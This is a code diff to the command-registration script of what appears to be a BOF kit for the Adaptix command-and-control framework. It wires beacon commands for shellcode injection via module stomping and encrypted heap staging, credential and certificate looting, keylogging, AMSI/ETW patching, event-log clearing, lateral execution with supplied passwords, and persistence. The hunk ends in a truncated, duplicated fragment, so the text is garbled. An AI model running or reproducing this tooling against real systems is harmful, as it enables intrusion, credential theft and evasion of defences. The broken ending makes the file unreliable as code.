@@ -687,125 +687,6 @@ cmd_svcstop.addArgString("service", true, "Service name");
 cmd_svcstop.addArgString("starttype", "Unused", "");
 cmd_svcstop.setPreHook(svc_hook("stop"));
 
-/* ---- catalog aliases ------------------------------------------------ */
-
-var cmd_netgrouplist = ax.create_command("bof-netgrouplist", "Domain groups (alias of bof-domaingroups)", "bof-netgrouplist CORP");
-cmd_netgrouplist.addArgString("domain", "Domain name (empty = current)", "");
-cmd_netgrouplist.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr", [parsed_json["domain"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "domaingroups")}" ${params}`, "BOF: domaingroups");
-});
-
-var cmd_netgrouplistmembers = ax.create_command("bof-netgrouplistmembers", "Domain group members (alias)", "bof-netgrouplistmembers \"Domain Admins\" CORP");
-cmd_netgrouplistmembers.addArgString("group", true, "Group name");
-cmd_netgrouplistmembers.addArgString("domain", "Domain name (empty = current)", "");
-cmd_netgrouplistmembers.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr,cstr", [parsed_json["group"], parsed_json["domain"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "netgroupmembers")}" ${params}`, "BOF: netgroupmembers");
-});
-
-var cmd_netgrouplistmembers2 = ax.create_command("bof-netgrouplistmembers2", "Domain group members (BOFHound alias)", "bof-netgrouplistmembers2 \"Domain Admins\"");
-cmd_netgrouplistmembers2.addArgString("group", true, "Group name");
-cmd_netgrouplistmembers2.addArgString("domain", "Domain name (empty = current)", "");
-cmd_netgrouplistmembers2.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr,cstr", [parsed_json["group"], parsed_json["domain"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "netgroupmembers")}" ${params}`, "BOF: netgroupmembers");
-});
-
-var cmd_netlocalgrouplist = ax.create_command("bof-netlocalgrouplist", "Local groups (alias of bof-netlocalgroups)", "bof-netlocalgrouplist 192.168.1.10");
-cmd_netlocalgrouplist.addArgString("host", "Hostname or IP (empty = local)", "");
-cmd_netlocalgrouplist.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr", [parsed_json["host"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "netlocalgroups")}" ${params}`, "BOF: netlocalgroups");
-});
-
-var cmd_netlocalgrouplistmembers = ax.create_command("bof-netlocalgrouplistmembers", "Local group members (alias)", "bof-netlocalgrouplistmembers Administrators");
-cmd_netlocalgrouplistmembers.addArgString("group", true, "Local group name");
-cmd_netlocalgrouplistmembers.addArgString("host", "Hostname or IP (empty = local)", "");
-cmd_netlocalgrouplistmembers.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr,cstr", [parsed_json["group"], parsed_json["host"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "netlocalgroupmembers")}" ${params}`, "BOF: netlocalgroupmembers");
-});
-
-var cmd_netuse_add = ax.create_command("bof-netuse_add", "Map a share (alias of bof-netuse)", "bof-netuse_add \\\\10.0.0.5\\C$ CORP\\user pass");
-cmd_netuse_add.addArgString("share", true, "UNC path");
-cmd_netuse_add.addArgString("user", "Username", "");
-cmd_netuse_add.addArgString("password", "Password", "");
-cmd_netuse_add.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr,cstr,cstr", [parsed_json["share"], parsed_json["user"], parsed_json["password"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "netuse")}" ${params}`, "BOF: netuse");
-});
-
-var cmd_portscanbof = ax.create_command("bof-portscanbof", "TCP port scan (alias of bof-portscan)", "bof-portscanbof 10.0.0.5 22,80,443");
-cmd_portscanbof.addArgString("host", true, "Hostname or IP");
-cmd_portscanbof.addArgString("ports", true, "Ports: 22,80,8000-8100");
-cmd_portscanbof.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr,cstr", [parsed_json["host"], parsed_json["ports"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "portscan")}" ${params}`, "BOF: portscan");
-});
-
-var cmd_netsession2 = ax.create_command("bof-netsession2", "SMB sessions (BOFHound alias)", "bof-netsession2 192.168.1.10");
-cmd_netsession2.addArgString("host", "Hostname or IP (empty = local)", "");
-cmd_netsession2.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr", [parsed_json["host"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "netsession")}" ${params}`, "BOF: netsession");
-});
-
-var cmd_get_password_policy = ax.create_command("bof-get_password_policy", "Password policy (alias)", "bof-get_password_policy CORP");
-cmd_get_password_policy.addArgString("domain", "Domain or host (empty = local)", "");
-cmd_get_password_policy.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr", [parsed_json["domain"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "passwordpolicy")}" ${params}`, "BOF: passwordpolicy");
-});
-
-function hash_hook(algo) {
-    return function (id, cmdline, parsed_json) {
-        let params = ax.bof_pack("cstr,cstr", [parsed_json["path"], algo]);
-        ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "hashfile")}" ${params}`, "BOF: hashfile " + algo);
-    };
-}
-
-var cmd_md5 = ax.create_command("bof-md5", "MD5 a file (alias of bof-hashfile)", "bof-md5 C:\\Windows\\System32\\ntdll.dll");
-cmd_md5.addArgString("path", true, "File path");
-cmd_md5.setPreHook(hash_hook("md5"));
-
-var cmd_sha1 = ax.create_command("bof-sha1", "SHA1 a file (alias of bof-hashfile)", "bof-sha1 C:\\Windows\\System32\\ntdll.dll");
-cmd_sha1.addArgString("path", true, "File path");
-cmd_sha1.setPreHook(hash_hook("sha1"));
-
-var cmd_sha256 = ax.create_command("bof-sha256", "SHA256 a file (alias of bof-hashfile)", "bof-sha256 C:\\Windows\\System32\\ntdll.dll");
-cmd_sha256.addArgString("path", true, "File path");
-cmd_sha256.setPreHook(hash_hook("sha256"));
-
-var cmd_get_priv = ax.create_command("bof-get_priv", "Enable a token privilege (alias)", "bof-get_priv SeDebugPrivilege");
-cmd_get_priv.addArgString("privilege", true, "Privilege name");
-cmd_get_priv.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr", [parsed_json["privilege"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "tokenpriv")}" ${params}`, "BOF: tokenpriv");
-});
-
-var cmd_enumdrives = ax.create_command("bof-enumdrives", "List drives (alias of bof-drives)", "bof-enumdrives");
-cmd_enumdrives.setPreHook(function (id, cmdline) {
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "drives")}"`, "BOF: drives");
-});
-
-var cmd_enumlib = ax.create_command("bof-enumlib", "List process modules (alias of bof-listmods)", "bof-enumlib 1234");
-cmd_enumlib.addArgInt("pid", "Process ID (0 = current)", 0);
-cmd_enumlib.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("int", [parsed_json["pid"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "listmods")}" ${params}`, "BOF: listmods");
-});
-
-var cmd_dumpwifi = ax.create_command("bof-dumpwifi", "Dump Wi-Fi profiles (alias of bof-wifi)", "bof-dumpwifi");
-cmd_dumpwifi.setPreHook(function (id, cmdline) {
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "wifi")}"`, "BOF: wifi");
-});
-
-var cmd_wifipasswords = ax.create_command("bof-wifipasswords", "Dump Wi-Fi passwords (alias of bof-wifi)", "bof-wifipasswords");
-cmd_wifipasswords.setPreHook(function (id, cmdline) {
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "wifi")}"`, "BOF: wifi");
-});
-
 /* ------------------------------------------------------------------ */
 /* Tier 1 native additions                                             */
 /* ------------------------------------------------------------------ */
@@ -930,22 +811,6 @@ cmd_schtasksrun.setPreHook(function (id, cmdline, parsed_json) {
     ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "schtasks")}" ${params}`, "BOF: schtasks run");
 });
 
-var cmd_addtaskscheduler = ax.create_command("bof-AddTaskScheduler", "Create a scheduled task (alias of bof-schtaskscreate)", "bof-AddTaskScheduler Updater C:\\Windows\\System32\\cmd.exe /c calc.exe");
-cmd_addtaskscheduler.addArgString("name", true, "Task name");
-cmd_addtaskscheduler.addArgString("command", true, "Executable to run");
-cmd_addtaskscheduler.addArgString("arguments", "Command arguments", "");
-cmd_addtaskscheduler.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr,cstr,cstr,cstr", ["create", parsed_json["name"], parsed_json["command"], parsed_json["arguments"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "schtasks")}" ${params}`, "BOF: schtasks create");
-});
-
-var cmd_deltaskscheduler = ax.create_command("bof-DelTaskScheduler", "Delete a scheduled task (alias of bof-schtasksdelete)", "bof-DelTaskScheduler Updater");
-cmd_deltaskscheduler.addArgString("task", true, "Task path");
-cmd_deltaskscheduler.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr,cstr,cstr,cstr", ["delete", parsed_json["task"], "", ""]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "schtasks")}" ${params}`, "BOF: schtasks delete");
-});
-
 var cmd_comhunter = ax.create_command("bof-comhunter", "Find hijackable COM registrations or set user-hive overrides", "bof-comhunter find");
 cmd_comhunter.addArgString("operation", "find, list, add, remove or treatas", "find");
 cmd_comhunter.addArgString("arg1", "CLSID, substring or DLL depending on operation", "");
@@ -1010,40 +875,6 @@ cmd_executesession.addArgString("command", true, "Command line");
 cmd_executesession.setPreHook(function (id, cmdline, parsed_json) {
     let params = ax.bof_pack("int,cstr", [parsed_json["session"], parsed_json["command"]]);
     ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "executesession")}" ${params}`, "BOF: executesession");
-});
-
-/* ---- Tier 1 catalog aliases ---------------------------------------- */
-
-var cmd_startwebclient = ax.create_command("bof-startwebclient", "Start the WebClient (WebDAV) service", "bof-startwebclient");
-cmd_startwebclient.setPreHook(function (id, cmdline) {
-    let params = ax.bof_pack("cstr,cstr,cstr", ["start", "WebClient", ""]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "svcctl")}" ${params}`, "BOF: svcctl start");
-});
-
-var cmd_enumhandles_alias = ax.create_command("bof-EnumHandles", "Per-process handle counts (alias of bof-enumhandles)", "bof-EnumHandles");
-cmd_enumhandles_alias.setPreHook(function (id, cmdline) {
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "enumhandles")}"`, "BOF: enumhandles");
-});
-
-var cmd_processhandles_alias = ax.create_command("bof-ProcessListHandles", "List handles in a process (alias of bof-processhandles)", "bof-ProcessListHandles 1234");
-cmd_processhandles_alias.addArgInt("pid", true, "Process ID");
-cmd_processhandles_alias.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("int", [parsed_json["pid"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "processhandles")}" ${params}`, "BOF: processhandles");
-});
-
-var cmd_adcs_enum_com = ax.create_command("bof-adcs_enum_com", "Enumerate ADCS CAs and templates (alias)", "bof-adcs_enum_com all");
-cmd_adcs_enum_com.addArgString("mode", "all, templates, services or ca", "all");
-cmd_adcs_enum_com.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr", [parsed_json["mode"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "adcs_enum")}" ${params}`, "BOF: adcs_enum");
-});
-
-var cmd_adcs_enum_com2 = ax.create_command("bof-adcs_enum_com2", "Enumerate ADCS CAs and templates (alias)", "bof-adcs_enum_com2 templates");
-cmd_adcs_enum_com2.addArgString("mode", "all, templates, services or ca", "all");
-cmd_adcs_enum_com2.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr", [parsed_json["mode"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "adcs_enum")}" ${params}`, "BOF: adcs_enum");
 });
 
 var cmd_dllhijack = ax.create_command("bof-dllhijack", "Find service DLL/path search-order hijack candidates", "bof-dllhijack all");
@@ -1765,16 +1596,6 @@ cmd_stacktrace.setPreHook(function (id, cmdline, parsed_json, ...parsed_lines) {
     ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "stacktrace")}" ${params}`, "BOF: stacktrace");
 });
 
-/* bof-pebdump is the same object as bof-pebwalk; pid 0 means this process. */
-var cmd_pebdump = ax.create_command("bof-pebdump", "Dump a PEB (image, command line, environment, modules, flags)", "bof-pebdump 0 all");
-cmd_pebdump.addArgInt("pid", "Target process ID (0 = current)", 0);
-cmd_pebdump.addArgString("mode", "image, cmd, env, modules, flags or all", "all");
-cmd_pebdump.addArgInt("reveal", "1 to print environment values", 0);
-cmd_pebdump.setPreHook(function (id, cmdline, parsed_json, ...parsed_lines) {
-    let params = ax.bof_pack("int,cstr,int", [parsed_json["pid"], parsed_json["mode"], parsed_json["reveal"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "pebwalk")}" ${params}`, "BOF: pebdump");
-});
-
 var cmd_lsaplugins = ax.create_command("bof-lsaplugins", "List LSA authentication/notification packages and lsass modules", "bof-lsaplugins");
 cmd_lsaplugins.setPreHook(function (id, cmdline, parsed_json, ...parsed_lines) {
     ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "lsaplugins")}"`, "BOF: lsaplugins");
@@ -2134,16 +1955,6 @@ cmd_scshellas.setPreHook(function (id, cmdline, parsed_json) {
     ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "scshellas")}" ${params}`, "BOF: scshellas");
 });
 
-var cmd_winrm_execas = ax.create_command("bof-winrm-execas", "Run a command over WS-Man with supplied credentials", "bof-winrm-execas bob password123 DC01 \"whoami\"");
-cmd_winrm_execas.addArgString("username", true, "Account name");
-cmd_winrm_execas.addArgString("password", true, "Account password");
-cmd_winrm_execas.addArgString("host", true, "Hostname, host:port or WS-Man URL");
-cmd_winrm_execas.addArgString("command", true, "Command to run");
-cmd_winrm_execas.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr,cstr,cstr,cstr", [parsed_json["host"], parsed_json["command"], parsed_json["username"], parsed_json["password"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "winrm-exec")}" ${params}`, "BOF: winrm-execas");
-});
-
 /* ------------------------------------------------------------------ */
 /* Fourth batch: recon, coercion, GPO, LAPS, injection, cleanup        */
 /* ------------------------------------------------------------------ */
@@ -2342,6 +2153,207 @@ cmd_fiber_exec.setPreHook(function (id, cmdline, parsed_json) {
 });
 
 var cmd_module_stomping = ax.create_command("bof-module-stomping", "Run shellcode from inside a loaded module", "bof-module-stomping amsi.dll C:\\temp\\payload.bin 1000");
+cmd_module_stomping.addArgString("module", true, "Module name or path");
+cmd_module_stomping.addArgString("file", true, "Raw x64 shellcode file");
+cmd_module_stomping.addArgString("offset", "Hex offset/RVA into the module", "1000");
+cmd_module_stomping.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,cstr,cstr", [parsed_json["module"], parsed_json["file"], parsed_json["offset"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "module-stomping")}" ${params}`, "BOF: module-stomping");
+});
+
+var cmd_heap_encrypt = ax.create_command("bof-heap-encrypt", "Stage shellcode encrypted in heap, then decrypt and run it", "bof-heap-encrypt C:\\temp\\payload.bin 5");
+cmd_heap_encrypt.addArgString("file", true, "Raw x64 shellcode file");
+cmd_heap_encrypt.addArgString("delay", "Dormant delay in seconds", "5");
+cmd_heap_encrypt.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,cstr", [parsed_json["file"], parsed_json["delay"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "heap-encrypt")}" ${params}`, "BOF: heap-encrypt");
+});
+
+var cmd_wam_accounts = ax.create_command("bof-wam-accounts", "Enumerate Microsoft Web Account Manager (WAM) accounts for the current user", "bof-wam-accounts");
+cmd_wam_accounts.setPreHook(function (id, cmdline) {
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "wam-accounts")}"`, "BOF: wam-accounts");
+});
+
+var cmd_ai_surface = ax.create_command("bof-ai-surface", "Report installed AI/Copilot components and key-store locations", "bof-ai-surface");
+cmd_ai_surface.setPreHook(function (id, cmdline) {
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "ai-surface")}"`, "BOF: ai-surface");
+});
+
+var cmd_asr_status = ax.create_command("bof-asr-status", "Report Windows Defender ASR rule state from policy and local settings", "bof-asr-status all");
+cmd_asr_status.addArgString("mode", "all or configured (only show explicitly set rules)", "all");
+cmd_asr_status.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr", [parsed_json["mode"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "asr-status")}" ${params}`, "BOF: asr-status");
+});
+
+var cmd_wevt_logon_enum = ax.create_command("bof-wevt-logon-enum", "Read recent 4624/4625/4672 Security logon events", "bof-wevt-logon-enum 25");
+cmd_wevt_logon_enum.addArgString("max", "Maximum events to show (default 25)", "");
+cmd_wevt_logon_enum.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr", [parsed_json["max"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "wevt-logon-enum")}" ${params}`, "BOF: wevt-logon-enum");
+});
+
+var cmd_session_view = ax.create_command("bof-session-view", "Detailed Terminal Services sessions matched with LSA logon sessions", "bof-session-view");
+cmd_session_view.setPreHook(function (id, cmdline) {
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "session-view")}"`, "BOF: session-view");
+});
+
+var cmd_com_probe = ax.create_command("bof-com-probe", "Check COM registration and activation for a CLSID or ProgID", "bof-com-probe WScript.Shell");
+cmd_com_probe.addArgString("clsid", true, "CLSID or ProgID to probe");
+cmd_com_probe.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr", [parsed_json["clsid"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "com-probe")}" ${params}`, "BOF: com-probe");
+});
+
+var cmd_window_handles_enum = ax.create_command("bof-window-handles-enum", "Enumerate top-level/child window handles and clipboard owner", "bof-window-handles-enum 1234");
+cmd_window_handles_enum.addArgString("pid", "Filter by process ID (empty = all)", "");
+cmd_window_handles_enum.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr", [parsed_json["pid"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "window-handles-enum")}" ${params}`, "BOF: window-handles-enum");
+});
+
+var cmd_ldapsearch_bofhound = ax.create_command("bof-ldapsearch-bofhound", "LDAP search formatted for BOFHound ingestion", "bof-ldapsearch-bofhound (objectClass=user) sAMAccountName,memberOf");
+cmd_ldapsearch_bofhound.addArgString("filter", true, "LDAP filter");
+cmd_ldapsearch_bofhound.addArgString("attrs", "Comma-separated attributes (empty = BOFHound defaults)", "");
+cmd_ldapsearch_bofhound.addArgString("base", "Search base (empty = defaultNamingContext)", "");
+cmd_ldapsearch_bofhound.addArgString("max", "Maximum results (default 250)", "");
+cmd_ldapsearch_bofhound.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,cstr,cstr,cstr", [parsed_json["filter"], parsed_json["attrs"], parsed_json["base"], parsed_json["max"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "ldapsearch-bofhound")}" ${params}`, "BOF: ldapsearch-bofhound");
+});
+
+var cmd_certstore_loot = ax.create_command("bof-certstore-loot", "Report private-key certificates with provider, container and exportability", "bof-certstore-loot all");
+cmd_certstore_loot.addArgString("which", "user, machine or all", "all");
+cmd_certstore_loot.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr", [parsed_json["which"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "certstore-loot")}" ${params}`, "BOF: certstore-loot");
+});
+
+var cmd_wallpaper_enum = ax.create_command("bof-wallpaper-enum", "Enumerate per-monitor desktop wallpaper through IDesktopWallpaper", "bof-wallpaper-enum");
+cmd_wallpaper_enum.setPreHook(function (id, cmdline) {
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "wallpaper-enum")}"`, "BOF: wallpaper-enum");
+});
+
+/* ------------------------------------------------------------------ */
+/* Registration                                                        */
+/* ------------------------------------------------------------------ */
+
+var group_recon = ax.create_commands_group("AdaptixBOFKit-Recon", [
+    cmd_whoami, cmd_env, cmd_ipconfig, cmd_arp, cmd_netstat, cmd_routeprint,
+    cmd_uptime, cmd_listpipes, cmd_drives, cmd_locale, cmd_resources,
+    cmd_windowlist, cmd_listmods, cmd_sessions, cmd_dir, cmd_proclist,
+    cmd_services, cmd_drivers,
+    cmd_useridletime, cmd_sessioninfo, cmd_regqueryrec, cmd_auditpol,
+    cmd_findmodule, cmd_filterdrivers, cmd_scenum, cmd_regsession,
+    cmd_edrrecon, cmd_enumsysmon, cmd_whereami, cmd_enumrwx,
+    cmd_vulndrivers, cmd_enumdotnet, cmd_safeharbor,
+    cmd_cacls, cmd_geolocation, cmd_evtxsearch, cmd_finduserhooks,
+    cmd_enumhandles, cmd_processhandles,
+    cmd_killprocess, cmd_vssenum, cmd_wfpenum,
+    cmd_tasklist, cmd_netconn, cmd_driversigs, cmd_wmi_query, cmd_msi_search,
+    cmd_screenspy, cmd_keylogger, cmd_browserhist, cmd_findcreds,
+    cmd_installedpatches, cmd_namedpipeserver, cmd_envvarhunt, cmd_tokenlist,
+    cmd_heapwalk, cmd_heapsniff, cmd_threadlist, cmd_vamap, cmd_stacktrace,
+    cmd_lsaplugins, cmd_secpackages, cmd_cbtables,
+    cmd_sysinfodump, cmd_objectdir, cmd_kernelobjects, cmd_minifilterenum,
+    cmd_callbackenum, cmd_etwenum, cmd_wdstatus, cmd_amsilist, cmd_ppllist,
+    cmd_shimdb, cmd_bamdump, cmd_amcachehunt, cmd_prefetchlist,
+    cmd_syscachehive, cmd_detecthooks, cmd_findobjects, cmd_consolehist,
+    cmd_installedapps, cmd_shadowstack_check,
+    cmd_sccm_enum, cmd_wsus_check, cmd_netscaler_check, cmd_mdicheck,
+    cmd_aadj_info, cmd_azuread_enum, cmd_mitm6_check, cmd_printercap,
+    cmd_bitlocker_status, cmd_drivermap, cmd_cfi_check, cmd_rop_gadget_scan,
+    cmd_ai_surface, cmd_asr_status, cmd_wevt_logon_enum, cmd_session_view,
+    cmd_com_probe, cmd_window_handles_enum, cmd_wallpaper_enum
+]);
+ax.register_commands_group(group_recon, ["beacon"], ["windows"], []);
+
+var group_network = ax.create_commands_group("AdaptixBOFKit-Network", [
+    cmd_portscan, cmd_nslookup, cmd_netshares, cmd_netview, cmd_netuse,
+    cmd_netuse_list, cmd_nettime, cmd_netloggedon, cmd_netsession,
+    cmd_listdns, cmd_probe, cmd_smbinfo, cmd_enumwebclient, cmd_nbtscan,
+    cmd_icmpscan, cmd_rpcmap, cmd_dfscoerce, cmd_porthunt,
+    cmd_wpadcheck, cmd_dnscache, cmd_iptables, cmd_wifiprofiles,
+    cmd_arpspoofcheck, cmd_smbrelay_check, cmd_petitpotam, cmd_printerbug,
+    cmd_shadowcoerce, cmd_webdav_trigger
+]);
+ax.register_commands_group(group_network, ["beacon"], ["windows"], []);
+
+var group_lateral = ax.create_commands_group("AdaptixBOFKit-Lateral", [
+    cmd_smbexec, cmd_wmiexec, cmd_dcomexec, cmd_scshell, cmd_winrm_exec,
+    cmd_smbexecas, cmd_wmiexecas, cmd_dcomexecas, cmd_scshellas,
+    cmd_rdphijack
+]);
+ax.register_commands_group(group_lateral, ["beacon"], ["windows"], []);
+
+var group_ad = ax.create_commands_group("AdaptixBOFKit-AD", [
+    cmd_netuser, cmd_netlocalgroups, cmd_netlocalgroupmembers,
+    cmd_domaingroups, cmd_netgroupmembers, cmd_passwordpolicy, cmd_domaininfo,
+    cmd_ldapsearch, cmd_addmachineaccount, cmd_lapsdump,
+    cmd_adcs_enum, cmd_ldapsecuritycheck,
+    cmd_kerberoast, cmd_spnroast, cmd_asreproast, cmd_gpocheck, cmd_trustdump,
+    cmd_dacledit, cmd_shadowcred, cmd_rbcd, cmd_dnsdump, cmd_groupmanagedpw,
+    cmd_dclist, cmd_oumap, cmd_aclsweep, cmd_msadmcs,
+    cmd_serviceprincipalmap, cmd_domainpolicycheck, cmd_sidhist,
+    cmd_adminsdcheck, cmd_delegationcheck,
+    cmd_exchangeversion, cmd_exchangeprivesc, cmd_spraycheck,
+    cmd_foreignmembers, cmd_sidfiltercheck, cmd_laps2dump,
+    cmd_gpolinkcheck, cmd_gpoforcepush, cmd_gpoedit,
+    cmd_ldapsearch_bofhound
+]);
+ax.register_commands_group(group_ad, ["beacon"], ["windows"], []);
+
+var group_creds = ax.create_commands_group("AdaptixBOFKit-Creds", [
+    cmd_credman, cmd_wifi, cmd_autologon,
+    cmd_procdump, cmd_regsave, cmd_dpapissystem, cmd_certdump,
+    cmd_clipboard, cmd_notethief, cmd_klist, cmd_kerbhash,
+    cmd_vaultdump, cmd_dpapiblobdec, cmd_chromecreds, cmd_recentfiles,
+    cmd_sshagentkeys, cmd_lsasecrets, cmd_dpapimasterkey, cmd_vaultdump_full,
+    cmd_chromecreds_abe, cmd_tgtdeleg, cmd_ptt, cmd_dpapi_chrome_v20,
+    cmd_credphish, cmd_clipboard_monitor, cmd_sam_ntload, cmd_tokenvault,
+    cmd_wam_accounts, cmd_certstore_loot
+]);
+ax.register_commands_group(group_creds, ["beacon"], ["windows"], []);
+
+var group_privesc = ax.create_commands_group("AdaptixBOFKit-Privesc-Evasion", [
+    cmd_tokenpriv, cmd_uacstatus, cmd_unhook, cmd_etwpatch, cmd_amsipatch,
+    cmd_hidefile, cmd_cleareventlog, cmd_addexclusion,
+    cmd_enableefs, cmd_blindeventlog, cmd_enumexclusions, cmd_delexclusion,
+    cmd_dllhijack,
+    cmd_maketoken, cmd_stealtoken, cmd_reverttoken, cmd_listimpersonation,
+    cmd_getsystem_svc, cmd_injectapc, cmd_injectthread, cmd_earlybird,
+    cmd_ghostwrite, cmd_ppidspoof, cmd_blockdlls, cmd_acldeny,
+    cmd_timestomp, cmd_schtaskshide, cmd_threadhide, cmd_uacbypass,
+    cmd_printspoofer, cmd_patchwow64, cmd_handlestrip, cmd_aclprotect,
+    cmd_serviceperms, cmd_unquotedpaths, cmd_tokenimpersonate,
+    cmd_namedpipeimpersonate, cmd_pplkill, cmd_patchntdll, cmd_evtxpatch,
+    cmd_privkit, cmd_elevate_trusted, cmd_stomp_pe, cmd_parentless,
+    cmd_wdtoggle, cmd_mplog_wipe, cmd_usnjrnl_stomp, cmd_ads_write,
+    cmd_ads_exec, cmd_fiber_exec, cmd_module_stomping, cmd_heap_encrypt
+]);
+ax.register_commands_group(group_privesc, ["beacon"], ["windows"], []);
+
+var group_persist = ax.create_commands_group("AdaptixBOFKit-Persistence", [
+    cmd_regquery, cmd_regset, cmd_regdelete, cmd_runkey,
+    cmd_svccreate, cmd_svcdelete, cmd_svcconfig, cmd_svcstart, cmd_svcstop,
+    cmd_schtasksenum, cmd_schtasksquery, cmd_schtaskscreate,
+    cmd_schtasksdelete, cmd_schtasksrun, cmd_comhunter, cmd_trustme,
+    cmd_addlocalcert,
+    cmd_addfirewallrule, cmd_lnkgenerator, cmd_wmisubscription, cmd_ifeo,
+    cmd_ghost_task, cmd_printmonitor, cmd_bitsjob, cmd_netshpersistence,
+    cmd_appinit, cmd_startup_lnk
+]);
+ax.register_commands_group(group_persist, ["beacon"], ["windows"], []);
+
+var group_post = ax.create_commands_group("AdaptixBOFKit-Post", [
+    cmd_inject, cmd_hashfile, cmd_download,
+    cmd_screenshot, cmd_enumfiles,
+    cmd_executesession, cmd_selfdelete, cmd_prefetchdel, cmd_clearmplog,
+    cmd_pebwalk, cmd_pipeexec, cmd_syscallstub,
+    cmd_filedel_secure, cmd_certstore_drop, cmd_rpcss_token
+]);
+ax.register_commands_group(group_post, ["beacon"], ["windows"], []);
+un shellcode from inside a loaded module", "bof-module-stomping amsi.dll C:\\temp\\payload.bin 1000");
 cmd_module_stomping.addArgString("module", true, "Module name or path");
 cmd_module_stomping.addArgString("file", true, "Raw x64 shellcode file");
 cmd_module_stomping.addArgString("offset", "Hex offset/RVA into the module", "1000");
